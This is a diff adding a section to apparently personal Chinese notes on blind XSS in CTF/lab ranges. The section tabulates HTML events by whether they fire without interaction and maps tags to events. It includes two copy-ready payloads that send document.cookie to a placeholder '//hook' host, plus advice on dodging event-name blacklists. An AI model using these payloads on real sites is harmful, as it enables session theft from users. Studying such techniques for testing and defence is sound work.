@@ -612,3 +612,87 @@ bot 打开页面往往几秒内就关了，图还没「失败」，onerror 根�
 - 顺带一提：这个场景下 `this.src` 写法无效（见 9.2），必须用 `new Image().src`。
 
 **排查顺序**：先看返回 HTML 有没有被过滤 → 再换 `src=1` 测时序 → 最后看响应头 `Content-Security-Policy` 有没有 `img-src` 限制。
+---
+
+## 10. 事件（Event）整理表
+
+> 一句话原则：盲打时 bot 打开页面几秒就走，**只有「零交互事件」值得赌**，剩下的全看运气。9.3 那四行是这里的一个子集。
+
+### 10.1 零交互：payload 一渲染就执行
+
+| 事件 | 挂在什么标签 | 触发条件 | 依赖 | 备注 |
+|---|---|---|---|---|
+| `onerror` | img / script / input type=image / audio / video / source | 资源加载**失败** | 一次失败请求 | `src=x` 同域 404 最快；`src` 指外域可能超时 |
+| `onload` | svg / iframe / body / img / video | 资源加载**成功**或解析完成 | 一次请求或解析 | `<svg onload=...>` 解析即触发，最经典 |
+| `onfocus` + `autofocus` | input / textarea / select | 元素自动获得焦点 | 无 | **同步执行**，不等网络、不等用户，319 靠它 |
+| `onanimationstart` | 任意元素 + CSS 动画 | `@keyframes` 动画开始 | 页面里有对应 CSS | 专治只黑 `onerror`/`onload` 的过滤 |
+| `ontoggle` | details | `open` 状态改变 | 标签带 `open` | `<details open ontoggle=...>` |
+| `onbegin` | SVG 的 animate / set | SMIL 动画开始 | 无 | Chrome 支持，冷门好用 |
+| `onstart` | marquee | 开始滚动 | 无 | 老标签，新浏览器兼容性不稳 |
+| `onbeforematch` | 带 `hidden="until-found"` 的元素 | 页内查找命中 | 基本不会触发 | 知道有这回事就行 |
+| `oncontentvisibilityautostatechange` | 带 `content-visibility:auto` 的元素 | 进入渲染范围 | Chrome 111+ | 太新，靶场少 |
+| `onscrollend` | 滚动容器 | 滚动结束 | 需要滚动 | 新特性，同上 |
+
+两个能直接抄的例子：
+
+```
+<style>@keyframes x{}</style><img style="animation:x 1s" onanimationstart="new Image().src='//hook?c='+document.cookie">
+```
+
+```
+<details open ontoggle="new Image().src='//hook?c='+document.cookie">
+```
+
+### 10.2 半自动：要页面自己发生点变化
+
+| 事件 | 触发条件 | 实战可用性 |
+|---|---|---|
+| `onhashchange` | URL 的 `#` 部分变化 | 低，bot 不会去改 hash |
+| `onpopstate` | 前进/后退 | 低 |
+| `onpageshow` | 页面显示（含 BFCache 恢复） | 中，写在 body 上偶尔能抢到首次显示 |
+| `onresize` | 窗口尺寸变化 | 低，bot 窗口尺寸固定 |
+| `onscroll` | 发生滚动 | 低，除非页面自己滚 |
+| `onstorage` | 同一源另一标签页改了 localStorage | 极低 |
+| `onmessage` | 收到 postMessage | 需要配合发送方 |
+| `ontransitionend` | CSS 过渡真的跑完 | 中，需要先有属性变化 |
+| `onloadedmetadata` / `oncanplay` | 音视频元数据就绪 | 中，依赖资源能加载 |
+
+### 10.3 需要人动手：盲打基本无效
+
+| 事件 | 需要什么 |
+|---|---|
+| `onclick` / `onmousedown` / `onpointerdown` | 点一下 |
+| `onmouseover` / `onmouseenter` / `onpointerover` / `onmousemove` | 鼠标划过来 |
+| `onkeydown` / `onkeyup` / `onkeypress` | 敲键盘 |
+| `oninput` / `onchange` | 在输入框里改内容 |
+| `onsubmit` / `onreset` | 提交 / 重置表单 |
+| `oncontextmenu` | 右键 |
+| `oncopy` / `oncut` / `onpaste` | 复制剪切粘贴 |
+| `ondragstart` / `ondrop` | 拖拽 |
+| `onwheel` / `onscroll`（人为） | 滚轮 / 手动滚动 |
+| `ontouchstart` / `ontouchend` | 触屏 |
+| `onfocus`（不带 autofocus）/ `onblur` | 手动点进点出 |
+| `ondblclick` | 双击 |
+
+**注意**：`onmouseover` 这类偶尔也会中——有些靶场 bot 用的是真实浏览器窗口，鼠标默认停在 (0,0) 或会动一下，但那属于运气，不能当方案。
+
+### 10.4 按标签反查（写 payload 时最常用）
+
+| 标签 | 能挂的零交互事件 |
+|---|---|
+| `img` | `onerror`、`onload` |
+| `svg` | `onload`、`onbegin`（SMIL）、`onend`、`onrepeat` |
+| `input` | `onfocus`（配 `autofocus`）、`onblur`、`oninput`、`onchange` |
+| `details` | `ontoggle` |
+| `body` | `onload`、`onpageshow`、`onhashchange`、`onresize` |
+| `iframe` | `onload`、`onerror` |
+| `video` / `audio` | `onerror`、`onloadedmetadata`、`onplay`、`onended` |
+| `marquee` | `onstart` |
+| 任意元素 | `onanimationstart`、`ontransitionend`、`onpointerover` |
+
+### 10.5 选事件的四条原则
+
+1. **能发请求就 `onerror` / `onload`**，这是最通用的两个；`src=x` 走同域 404 比打外域稳得多。
+2. **发不出请求就 `onfocus` + `autofocus`**，它是唯一「不等任何外部条件、解析完立刻执行」的事件。
+3. **事件名被黑名单拦了就换同级别冷门事件**：`onanimationstart`、`ontoggle`、`onbegin`，触发条件一样是零交互。
+4. **`this` 只在能自然触发该事件的元素上才有意义**（见 9.2），换了标签就老实写 `new Image().src`。
